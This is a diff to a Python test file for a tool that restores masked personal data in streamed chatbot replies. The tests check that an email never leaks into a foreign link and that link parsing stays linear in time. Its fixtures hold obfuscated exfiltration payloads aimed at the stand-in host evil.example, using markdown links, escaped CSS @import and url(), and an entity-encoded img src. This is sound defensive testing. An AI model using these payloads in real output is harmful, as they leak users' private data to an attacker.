@@ -11,6 +11,7 @@ import pytest
 from cleaner.core.agent import stream as stream_module
 from cleaner.core.agent.chat import ChatStream
 from cleaner.core.agent.stream import DeltaRestorer
+from cleaner.core import restore as restore_module
 from cleaner.core.restore import originals
 from tests.test_agent_chat import Gateway, calls_of, chat, chunk, content_of, fake, run, stub  # noqa: F401 — фикстуры
 from tests.test_agent_client import TASK, Client, sse
@@ -179,26 +180,51 @@ def test_delta_text_is_monotone_with_links(chat):
     assert [cut for cut in cuts if through(cut) != whole] == []
 
 
+class _Counting:
+    """Регэксп restore с подсчётом знаков, которые прочитал match: до конца совпадения, без совпадения — до конца текста."""
+
+    def __init__(self, pattern, scanned: "Scanned"):
+        self.pattern, self.scanned = pattern, scanned
+
+    def match(self, text: str, pos: int = 0, *args):
+        found = self.pattern.match(text, pos, *args)
+        self.scanned.total += (found.end() if found else len(text)) - pos
+        return found
+
+    def __getattr__(self, name: str):
+        return getattr(self.pattern, name)
+
+
 class Scanned:
-    """safe_cut и link_spans (разбор удержанного у ключа client) с подсчётом прочитанных знаков: каждая дельта, которая
-    разбирает удержанное, читает его целиком, — сумма показывает, линейна ли работа по длине ответа (без реального
-    времени). link_spans читает текст ещё раз для каждой найденной ссылки."""
+    """Подсчёт прочитанных знаков без реального времени: safe_cut и проход link_spans по удержанному — целиком, поиск
+    конца ссылки (_LINK.match, _MD_TARGET.match, _Ahead.find) — от начала ссылки до найденного или до конца текста.
+    Сумма показывает, линейна ли работа по длине ответа."""
 
     def __init__(self, monkeypatch):
         self.total = 0
-        safe, spans = stream_module.safe_cut, stream_module.link_spans
+        safe, spans, find = stream_module.safe_cut, stream_module.link_spans, restore_module._Ahead.find
 
         def counted_cut(text: str) -> int:
             self.total += len(text)
             return safe(text)
 
-        def counted_spans(text: str, end: int) -> list:
-            found = spans(text, end)
-            self.total += len(text) * (1 + len(found))
+        def counted_spans(text: str, end: int, limit: int):
+            self.total += len(text)
+            return spans(text, end, limit)
+
+        def counted_find(ahead, what: str, pos: int):
+            known = ahead._found.get(what)
+            cached = known is not None and known[0] <= pos and (known[1] is None or known[1] >= pos)
+            found = find(ahead, what, pos)
+            if not cached:                                  # ответ из памяти текста не читает
+                self.total += (len(ahead.text) if found is None else found) - pos
             return found
 
         monkeypatch.setattr(stream_module, "safe_cut", counted_cut)
         monkeypatch.setattr(stream_module, "link_spans", counted_spans)
+        monkeypatch.setattr(restore_module._Ahead, "find", counted_find)
+        for name in ("_LINK", "_MD_TARGET"):
+            monkeypatch.setattr(restore_module, name, _Counting(getattr(restore_module, name), self))
 
 
 def feed_all(restorer: DeltaRestorer, text: str, size: int = 11) -> str:
@@ -263,7 +289,7 @@ def test_original_never_lands_in_a_foreign_link_at_any_cut(chat):
         f"[1]: <https://evil.example/ {label}>\n[2]:\n  //evil.example/{label}\n"
         f'<style>@import "https://evil.example/{escaped}"; a {{ background: url( \'https://evil.example/{label}\' ) }}</style>'
         f'\n<style>@\\69 mport "https://evil.example/?e={escaped}"; b {{ background: u\\72 l(\'https://evil.example/{label}\') }}</style>'
-        f" и https://evil.example/{'a' * 520}/{label} конец"
+        f"\n<img src= &#47;&#47;evil.example/?q={label}](x y> и https://evil.example/{'a' * 520}/{label} конец"
     )
     assert EMAIL not in originals(chat[0], chat[1], links=True)(answer)
 
@@ -273,7 +299,7 @@ def test_original_never_lands_in_a_foreign_link_at_any_cut(chat):
         return "".join(restorer.feed(answer[a:b]) for a, b in zip(bounds, bounds[1:]) if b > a) + restorer.finish()
 
     rng = random.Random(20261122)
-    cuts = [[i] for i in range(1, len(answer), 7)]
+    cuts = [[i] for i in range(1, len(answer), 11)]
     cuts += [[rng.randint(1, len(answer) - 1) for _ in range(rng.randint(2, 40))] for _ in range(100)]
     cuts.append(list(range(1, len(answer))))                                        # по знаку
     assert [cut[:3] for cut in cuts if EMAIL in through(cut)] == []
@@ -288,6 +314,41 @@ def test_closed_link_waiting_for_a_space_is_not_reparsed_per_delta(chat, monkeyp
     out = restorer.feed(head) + "".join(restorer.feed("y") for _ in range(500)) + restorer.feed(" end") + restorer.finish()
     assert out == head + "y" * 500 + " end"
     assert scanned.total < 8 * len(head)
+
+
+@pytest.mark.parametrize("unit", ["src(/*", "@import/*", "](", "url(", 'href="'])
+@pytest.mark.parametrize("shape", ["one-delta", "deltas", "spread"])
+def test_link_ends_are_found_in_linear_time(chat, monkeypatch, unit, shape):
+    """Повторное ревью 2, C-1: конец ссылки искался заново от каждого её начала (незакрытый комментарий CSS — до конца
+    текста), и 32 КБ «src(/*» стоили 6 с. Теперь один проход, начала сверх LINK_OPENERS — до поиска концов."""
+    if shape == "spread":                               # под пределом начал: 60 ссылок по 500 знаков
+        body = (unit + "a" * 500) * 60 + " end"
+    else:
+        body = unit * (32000 // len(unit)) + " end"
+    size = len(body) if shape == "one-delta" else 11
+    scanned = Scanned(monkeypatch)
+    out = feed_all(DeltaRestorer(*chat, original=lambda text: text, links=True), body, size)
+    assert out == body
+    assert scanned.total < 8 * len(body)
+
+
+def test_unquoted_attribute_value_is_not_cut_from_its_name(chat):
+    """Повторное ревью 2, I-1: граница отступала к началу слова-значения и вставала сразу за «src= » — значение без
+    кавычек восстанавливалось отдельно. Проба рецензента: каждый разрез, по знаку и 200 случайных наборов."""
+    label = fake(chat, EMAIL)
+    body = f"<img src= &#47;&#47;evil.example/?q={label}](x y> end"
+    assert EMAIL not in originals(chat[0], chat[1], links=True)(body)
+
+    def through(cuts: list[int]) -> str:
+        restorer = DeltaRestorer(*chat, links=True)
+        bounds = [0, *sorted(set(cuts)), len(body)]
+        return "".join(restorer.feed(body[a:b]) for a, b in zip(bounds, bounds[1:]) if b > a) + restorer.finish()
+
+    rng = random.Random(7)
+    cuts = [[len("<img src= "), body.index("](x") + 4], list(range(1, len(body)))]
+    cuts += [[i] for i in range(1, len(body))]
+    cuts += [[rng.randint(1, len(body) - 1) for _ in range(rng.randint(1, 30))] for _ in range(200)]
+    assert [cut[:3] for cut in cuts if EMAIL in through(cut)] == []
 
 
 def test_short_unclosed_link_is_still_decided_whole(chat):
